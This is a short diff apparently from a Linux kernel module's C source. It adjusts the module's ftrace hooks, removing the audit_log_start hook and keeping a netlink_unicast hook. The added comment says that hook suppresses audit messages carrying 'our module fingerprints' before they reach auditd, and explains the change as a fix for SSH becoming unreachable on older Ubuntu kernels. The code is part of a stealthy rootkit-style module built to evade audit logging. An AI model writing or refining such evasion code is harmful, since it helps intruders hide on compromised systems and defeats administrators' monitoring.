@@ -665,8 +665,12 @@ static notrace int hook_netlink_unicast_kp(struct pt_regs *regs)
     return 0;
 }
 
+/* audit_log_start_kp removed from <4.17 hooks: on Ubuntu 4.4, [FTRACE]
+ * kprobes on audit_log_start fire for every SSH login audit event and
+ * cause SSH to be unreachable after boot. netlink_unicast_kp alone is
+ * sufficient to drop audit messages containing our module fingerprints
+ * before they reach kauditd/auditd. */
 static struct ftrace_hook hooks[] = {
-    HOOK("audit_log_start",  hook_audit_log_start_kp,  NULL),
     HOOK("netlink_unicast",  hook_netlink_unicast_kp,  NULL),
 };
 #endif
